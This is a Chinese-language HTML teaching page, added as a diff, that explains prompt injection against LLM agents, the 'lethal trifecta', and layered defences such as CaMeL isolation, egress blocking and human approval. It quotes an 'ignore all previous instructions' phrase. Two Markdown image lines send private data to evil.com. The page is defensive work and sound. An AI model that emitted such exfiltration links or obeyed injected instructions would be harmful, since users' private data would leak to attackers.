@@ -1,0 +1,436 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Prompt Injection · 提示词注入与防数据外泄</title>
+  <style>
+    :root {
+      --bg: #faf9f5;
+      --surface: #ffffff;
+      --surface-2: #f4f2ec;
+      --border: #e5e2d8;
+      --border-strong: #d3cec0;
+      --text: #141413;
+      --text-2: #4a4945;
+      --text-3: #78756d;
+      --accent: #d97757;
+      --accent-dark: #b85a3a;
+      --accent-soft: #f9ebe5;
+      --blue: #2f6db0;
+      --blue-soft: #eaf2fb;
+      --green: #2e7d5b;
+      --green-soft: #e7f4ee;
+      --purple: #6e52a8;
+      --purple-soft: #f2eefb;
+      --red: #b83d3d;
+      --red-soft: #fbeaea;
+      --radius: 10px;
+      --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      --sans: -apple-system, BlinkMacSystemFont, "Segoe UI", "PingFang SC", "Hiragino Sans GB", "Microsoft YaHei", sans-serif;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html { scroll-behavior: smooth; }
+    body {
+      font-family: var(--sans);
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.6;
+      font-size: 14px;
+      -webkit-font-smoothing: antialiased;
+    }
+    .top-nav {
+      position: sticky;
+      top: 0;
+      z-index: 50;
+      background: rgba(250, 249, 245, 0.92);
+      backdrop-filter: blur(10px);
+      border-bottom: 1px solid var(--border);
+    }
+    .nav-inner {
+      max-width: 1120px;
+      margin: 0 auto;
+      padding: 10px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+    .brand { display: flex; align-items: center; gap: 8px; font-weight: 700; font-size: 14px; }
+    .brand-dot { width: 9px; height: 9px; border-radius: 50%; background: var(--accent); }
+    .nav-links { display: flex; gap: 6px; flex-wrap: wrap; }
+    .nav-links a {
+      text-decoration: none;
+      color: var(--text-2);
+      font-size: 12.5px;
+      padding: 4px 10px;
+      border-radius: 999px;
+      border: 1px solid transparent;
+      transition: all .15s;
+    }
+    .nav-links a:hover { color: var(--text); background: var(--surface-2); }
+    .nav-links a.active {
+      color: var(--accent-dark);
+      background: var(--accent-soft);
+      border-color: #ecc6b6;
+      font-weight: 600;
+    }
+    main { max-width: 1120px; margin: 0 auto; padding: 20px 20px 44px; }
+    section { scroll-margin-top: 64px; margin-bottom: 28px; }
+    .sec-head {
+      display: flex;
+      align-items: baseline;
+      justify-content: space-between;
+      gap: 12px;
+      margin-bottom: 12px;
+      padding-bottom: 8px;
+      border-bottom: 1px solid var(--border);
+      flex-wrap: wrap;
+    }
+    .sec-head h2 { font-size: 16.5px; font-weight: 700; display: flex; align-items: center; gap: 8px; }
+    .sec-num {
+      font-family: var(--mono);
+      font-size: 11.5px;
+      color: var(--accent-dark);
+      background: var(--accent-soft);
+      padding: 2px 7px;
+      border-radius: 6px;
+    }
+    .sec-hint { font-size: 12.5px; color: var(--text-3); }
+
+    .split {
+      display: grid;
+      grid-template-columns: minmax(0, 1.48fr) minmax(300px, 1fr);
+      gap: 14px;
+      align-items: start;
+    }
+    @media (max-width: 880px) { .split { grid-template-columns: 1fr; } }
+
+    .diagram-box {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 12px;
+    }
+    .diagram-box svg { width: 100%; height: auto; display: block; }
+
+    .side-panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 15px 16px;
+      position: sticky;
+      top: 64px;
+    }
+    .badge {
+      display: inline-block;
+      font-family: var(--mono);
+      font-size: 11px;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: var(--accent-soft);
+      color: var(--accent-dark);
+      margin-bottom: 8px;
+      font-weight: 600;
+    }
+    .side-panel h3 { font-size: 15px; margin-bottom: 8px; }
+    .side-panel p { font-size: 13px; color: var(--text-2); margin-bottom: 10px; }
+    .side-panel ul { padding-left: 16px; font-size: 12.8px; color: var(--text-2); }
+    .side-panel li { margin-bottom: 5px; }
+    .kv-box {
+      background: var(--surface-2);
+      border-left: 3px solid var(--accent);
+      padding: 8px 10px;
+      border-radius: 0 6px 6px 0;
+      font-size: 12.3px;
+      color: var(--text-2);
+      margin-top: 10px;
+    }
+
+    .grid-2 { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 12px; }
+    .grid-3 { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 12px; }
+    @media (max-width: 860px) { .grid-2, .grid-3 { grid-template-columns: 1fr; } }
+
+    .card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 14px 15px;
+    }
+    .card h3 { font-size: 14px; margin-bottom: 7px; display: flex; align-items: center; gap: 6px; }
+    .card p, .card li { font-size: 12.8px; color: var(--text-2); }
+    .card ul { padding-left: 16px; }
+    .card li { margin-bottom: 4px; }
+
+    .pill {
+      display: inline-block;
+      font-family: var(--mono);
+      font-size: 10.5px;
+      padding: 1px 7px;
+      border-radius: 999px;
+      font-weight: 600;
+    }
+    .pill-o { background: var(--accent-soft); color: var(--accent-dark); }
+    .pill-b { background: var(--blue-soft); color: var(--blue); }
+    .pill-g { background: var(--green-soft); color: var(--green); }
+    .pill-r { background: var(--red-soft); color: var(--red); }
+
+    .table-wrap {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      overflow-x: auto;
+    }
+    table { width: 100%; border-collapse: collapse; font-size: 12.8px; }
+    th, td {
+      text-align: left;
+      padding: 9px 12px;
+      border-bottom: 1px solid var(--border);
+      vertical-align: top;
+    }
+    th { background: var(--surface-2); font-weight: 600; color: var(--text); font-size: 12.3px; }
+    tr:last-child td { border-bottom: none; }
+
+    code {
+      font-family: var(--mono);
+      font-size: 11.8px;
+      background: var(--surface-2);
+      padding: 1px 5px;
+      border-radius: 4px;
+      color: var(--accent-dark);
+    }
+
+    .svg-node { cursor: pointer; transition: opacity .15s; }
+    .svg-node:hover { opacity: .88; }
+    .svg-node.active .hl { stroke: var(--accent); stroke-width: 2.2; fill: rgba(217, 119, 87, 0.08); }
+  </style>
+</head>
+<body>
+  <nav class="top-nav">
+    <div class="nav-inner">
+      <div class="brand"><span class="brand-dot"></span><span>Prompt Injection · 提示词注入与防数据外泄</span></div>
+      <div class="nav-links">
+        <a href="#s-chain" class="active">01 注入链路与致命三要素</a>
+        <a href="#s-types">02 三类攻击面</a>
+        <a href="#s-def">03 架构级四层防御</a>
+        <a href="#s-red">04 红队评测</a>
+      </div>
+    </div>
+  </nav>
+
+  <main>
+    <!-- 01. Indirect Injection & Lethal Trifecta -->
+    <section id="s-chain">
+      <div class="sec-head">
+        <h2><span class="sec-num">01</span>间接提示词注入链路与“致命三要素（The Lethal Trifecta）”</h2>
+        <span class="sec-hint">根因：LLM 把“指令”和“外部数据”混在同一段 Token 流里，没有硬件级边界</span>
+      </div>
+
+      <div class="split">
+        <div class="diagram-box">
+          <svg viewBox="0 0 640 364" xmlns="http://www.w3.org/2000/svg">
+            <defs>
+              <marker id="pi-r" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1 L 10 5 L 0 9 z" fill="#b83d3d"/>
+              </marker>
+              <marker id="pi-g" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1 L 10 5 L 0 9 z" fill="#2e7d5b"/>
+              </marker>
+            </defs>
+
+            <!-- Step 0: Poisoned External Source -->
+            <g class="svg-node active" data-step="0">
+              <rect class="hl" x="18" y="14" width="604" height="62" rx="9" fill="#fbeaea" stroke="#b83d3d" stroke-width="1.5"/>
+              <text x="320" y="37" text-anchor="middle" font-size="11.8" font-weight="700" fill="#b83d3d">1. 不可信外部源藏毒（Untrusted Content）</text>
+              <text x="320" y="56" text-anchor="middle" font-size="10" fill="#4a4945">网页 / 邮件 / PDF / PR 评论 / 恶意 MCP 描述里埋藏隐藏指令（白字、注释、Unicode）</text>
+            </g>
+            <line x1="320" y1="76" x2="320" y2="96" stroke="#b83d3d" stroke-width="1.8" marker-end="url(#pi-r)"/>
+
+            <!-- Step 1: Token Stream Mix -->
+            <g class="svg-node" data-step="1">
+              <rect class="hl" x="18" y="100" width="604" height="62" rx="9" fill="#f9ebe5" stroke="#d97757" stroke-width="1.5"/>
+              <text x="320" y="123" text-anchor="middle" font-size="11.8" font-weight="700" fill="#141413">2. 经由 tool_result / RAG 混入 LLM 上下文（指令与数据混流）</text>
+              <text x="320" y="142" text-anchor="middle" font-size="10" fill="#4a4945">模型被劫持控制流：诱导去读私有文件/数据库（Private Data）并准备外发</text>
+            </g>
+            <line x1="320" y1="162" x2="320" y2="182" stroke="#b83d3d" stroke-width="1.8" marker-end="url(#pi-r)"/>
+
+            <!-- Step 2: Lethal Trifecta Box -->
+            <g class="svg-node" data-step="2">
+              <rect class="hl" x="18" y="186" width="604" height="84" rx="9" fill="#ffffff" stroke="#b83d3d" stroke-width="1.6" stroke-dasharray="5 3"/>
+              <text x="320" y="208" text-anchor="middle" font-size="11.8" font-weight="700" fill="#b83d3d">3. 致命三要素（The Lethal Trifecta）同时具备 → 必然发生数据外泄</text>
+              <rect x="32" y="218" width="178" height="40" rx="6" fill="#fbeaea" stroke="#b83d3d"/>
+              <text x="121" y="242" text-anchor="middle" font-size="10.2" font-weight="700" fill="#b83d3d">① 接触不可信输入</text>
+              <rect x="231" y="218" width="178" height="40" rx="6" fill="#fbeaea" stroke="#b83d3d"/>
+              <text x="320" y="242" text-anchor="middle" font-size="10.2" font-weight="700" fill="#b83d3d">② 访问私有敏感数据</text>
+              <rect x="430" y="218" width="178" height="40" rx="6" fill="#fbeaea" stroke="#b83d3d"/>
+              <text x="519" y="242" text-anchor="middle" font-size="10.2" font-weight="700" fill="#b83d3d">③ 具备外部通信通道</text>
+            </g>
+            <line x1="320" y1="270" x2="320" y2="290" stroke="#2e7d5b" stroke-width="1.8" marker-end="url(#pi-g)"/>
+
+            <!-- Step 3: Architectural Defense -->
+            <g class="svg-node" data-step="3">
+              <rect class="hl" x="18" y="294" width="604" height="58" rx="9" fill="#e7f4ee" stroke="#2e7d5b" stroke-width="1.6"/>
+              <text x="320" y="317" text-anchor="middle" font-size="11.8" font-weight="700" fill="#2e7d5b">4. 治本之道：架构级打断三要素（CaMeL 隔离 + 最小权限 + 出口封堵 + HITL）</text>
+              <text x="320" y="336" text-anchor="middle" font-size="9.8" fill="#4a4945">绝不指望模型 100% 免疫注入；只要系统层斩断外泄通道与高危写权限，劫持也造成不了实质破坏</text>
+            </g>
+          </svg>
+        </div>
+
+        <aside class="side-panel" id="pi-panel"></aside>
+      </div>
+    </section>
+
+    <!-- 02. Three Attack Vectors -->
+    <section id="s-types">
+      <div class="sec-head">
+        <h2><span class="sec-num">02</span>三大注入攻击面对比</h2>
+        <span class="sec-hint">间接注入（Indirect）与工具投毒远比直接越狱更危险</span>
+      </div>
+
+      <div class="table-wrap" style="margin-top:0;">
+        <table>
+          <thead>
+            <tr><th>攻击类型</th><th>载荷来源</th><th>危害特点</th><th>核心防线</th></tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><strong>直接注入（Direct）</strong></td>
+              <td>用户在输入框直接发越狱词（“忽略前面所有指令…”）</td>
+              <td>试图套取 System Prompt、绕过内容合规</td>
+              <td>指令层级对齐 + Input/Output 护栏 + 不在 System 放机密</td>
+            </tr>
+            <tr>
+              <td><strong>间接注入（Indirect）</strong></td>
+              <td>Agent 主动读取的网页、邮件、工单、PDF、RAG 文档</td>
+              <td><strong>最高危</strong>：受害用户本人毫不知情，Agent 以用户权限替攻击者窃密</td>
+              <td>打断致命三要素 + CaMeL 隔离 + 高危动作强制 HITL</td>
+            </tr>
+            <tr>
+              <td><strong>工具/记忆投毒</strong></td>
+              <td>第三方 MCP <code>description</code> 藏指令，或把恶意规则写入长期 <code>MEMORY</code></td>
+              <td>持久化驻留，跨会话反复触发</td>
+              <td>工具 Schema 哈希钉扎审计 + 严禁不可信数据写入长期记忆</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- 03. Four-Layer Architectural Defense -->
+    <section id="s-def">
+      <div class="sec-head">
+        <h2><span class="sec-num">03</span>架构级四层纵深防御（含 DeepMind CaMeL 思想）</h2>
+        <span class="sec-hint">纯靠 Prompt 写“不要听网页里的指令”在红队测试下拦截率远低于 100%</span>
+      </div>
+
+      <div class="grid-2">
+        <div class="card">
+          <h3><span class="pill pill-g">防线 1</span> 拆散“致命三要素”</h3>
+          <p>负责抓取外部网页/读陌生邮件的 <strong>Subagent</strong> 只给纯只读提取权限，不挂载私密库、不给发邮件/外网 POST 工具，从拓扑上彻底消除外泄路径。</p>
+        </div>
+        <div class="card">
+          <h3><span class="pill pill-b">防线 2</span> 控制流与数据流分离（CaMeL）</h3>
+          <p>DeepMind <em>CaMeL</em>（arXiv:2503.18813）方案：由特权规划器先基于可信用户指令生成受限执行计划；不可信外部文本交给<strong>无工具权限的隔离 LLM（Quarantined LLM）</strong>只做结构化字段提取，并追踪污点数据流向。</p>
+        </div>
+        <div class="card">
+          <h3><span class="pill pill-r">防线 3</span> 封堵隐蔽外泄通道</h3>
+          <p>① 前端渲染 Markdown 时禁用未知域名图片/外链自动加载（防 <code>![a](https://evil.com/?k=secret)</code> 静默回传）；② Sandbox 默认断网或只放行严格域名白名单。</p>
+        </div>
+        <div class="card">
+          <h3><span class="pill pill-o">防线 4</span> 信任边界标记 + 高危 HITL</h3>
+          <p>用显式标签隔离外部数据（如 <code>&lt;untrusted_data&gt;</code>）作软防御；凡涉及对外发送、写库、改权限的操作强制触发人类审批确认。</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- 04. Red Teaming -->
+    <section id="s-red">
+      <div class="sec-head">
+        <h2><span class="sec-num">04</span>注入防护评测与回归验证</h2>
+        <span class="sec-hint">把安全攻防纳入自动化 Evals，上线前必跑红队回归集</span>
+      </div>
+
+      <div class="grid-3">
+        <div class="card">
+          <h3>① 间接注入回归集</h3>
+          <p>构造模拟恶意网页/邮件/工单样本（含 Base64 编码、多语种切换、伪造系统标签），验证 Agent 拒绝执行未授权工具。</p>
+        </div>
+        <div class="card">
+          <h3>② 金丝雀令牌（Canary Token）</h3>
+          <p>在测试沙箱埋入虚假敏感串 <code>CANARY_SECRET_9912</code>，检测是否被诱导外发或出现在对外请求/图片 URL 中。</p>
+        </div>
+        <div class="card">
+          <h3>③ 误杀率平衡（Utility vs Security）</h3>
+          <p>同步跑正常业务回归集，确保加强护栏后没有把正常的文档总结、代码审查需求误判为攻击。</p>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    const piSteps = [
+      {
+        badge: "阶段 1 · 攻击载荷潜伏",
+        title: "一切外部读取的内容都默认“不可信”",
+        desc: "在 Agent 场景下，攻击者不需要拿到你的账号——只要往你即将阅读的网页、简历 PDF、邮件或 GitHub Issue 里写一句隐藏提示词，就能埋下定时炸弹。",
+        bullets: [
+          "常见伪装：HTML 白色字体、隐藏注释、PDF 不可见图层、甚至图片里的文字（多模态视觉注入）。"
+        ],
+        kv: "<strong>核心心智：</strong>把所有工具返回（网页、邮件、工单、第三方 MCP 响应）都当作 SQL 注入里的“未转义用户输入”看待。"
+      },
+      {
+        badge: "阶段 2 · 指令与数据混流",
+        title: "为什么靠“训练更强模型”无法 100% 根治注入？",
+        desc: "Transformer 处理的是一维连续 Token 序列，不存在 CPU 里“代码段 vs 数据段（NX Bit）”那样的物理隔离。只要攻击文本进入上下文，就永远存在被模型误当作新指令执行的概率。",
+        bullets: [
+          "即使指令层级训练（Instruction Hierarchy）能挡住 90% 简单攻击，面对自适应变体攻击依然无法做到 100% 免疫。"
+        ],
+        kv: "<strong>工程推论：</strong>安全架构必须假设“模型随时可能被外部文本忽悠”，因此防线必须建在模型之外的 Harness 与权限层。"
+      },
+      {
+        badge: "阶段 3 · 致命三要素",
+        title: "Simon Willison 的 The Lethal Trifecta 模型",
+        desc: "当一个 Agent 同时满足：① 能读不可信外部内容；② 能访问用户私有数据；③ 具备对外发送信息的能力（发邮件、调 HTTP、甚至输出外链 Markdown 图片），攻击者就能构造完整窃密链。",
+        bullets: [
+          "经典隐蔽外泄：即便禁用发邮件工具，攻击者也能诱导模型在回复里输出 ![img](https://evil.com/steal?d=<私有数据>)，用户浏览器一渲染图片，数据瞬间外泄！"
+        ],
+        kv: "<strong>面试必背：</strong>能完整讲出 Lethal Trifecta 和 Markdown 图片外泄案例，直接证明你懂一线实战安全。"
+      },
+      {
+        badge: "阶段 4 · 架构级治本防御",
+        title: "打断三要素 + 控制流/数据流隔离（CaMeL）",
+        desc: "真正的解法不是把 Prompt 越写越长，而是通过架构设计阻断攻击后果：拆分子 Agent 最小权限、借鉴 CaMeL 将规划模型与数据提取模型隔离、封堵隐蔽外链、高危外发强制 HITL。",
+        bullets: [
+          "配合 Credential Proxy：沙箱与上下文里本身就没有真实密钥，进一步压缩爆炸半径。"
+        ],
+        kv: "<strong>防线组合：</strong>Prompt 边界隔离（降概率）+ 架构打断三要素（消路径）+ Tool Gate & HITL（兜底线）。"
+      }
+    ];
+
+    const panel = document.getElementById('pi-panel');
+    const nodes = document.querySelectorAll('.svg-node');
+    function renderStep(i) {
+      const d = piSteps[i];
+      panel.innerHTML = `
+        <span class="badge">${d.badge}</span>
+        <h3>${d.title}</h3>
+        <p>${d.desc}</p>
+        <ul>${d.bullets.map(b => `<li>${b}</li>`).join('')}</ul>
+        <div class="kv-box">${d.kv}</div>
+      `;
+      nodes.forEach((n, idx) => n.classList.toggle('active', idx === i));
+    }
+    nodes.forEach((n, idx) => n.onclick = () => renderStep(idx));
+    renderStep(0);
+
+    const navAs = document.querySelectorAll('.nav-links a');
+    const obs = new IntersectionObserver(es => {
+      es.forEach(e => {
+        if (e.isIntersecting) navAs.forEach(a => a.classList.toggle('active', a.getAttribute('href') === '#' + e.target.id));
+      });
+    }, { rootMargin: '-15% 0px -70% 0px' });
+    document.querySelectorAll('section').forEach(s => obs.observe(s));
+  </script>
+</body>
+</html>
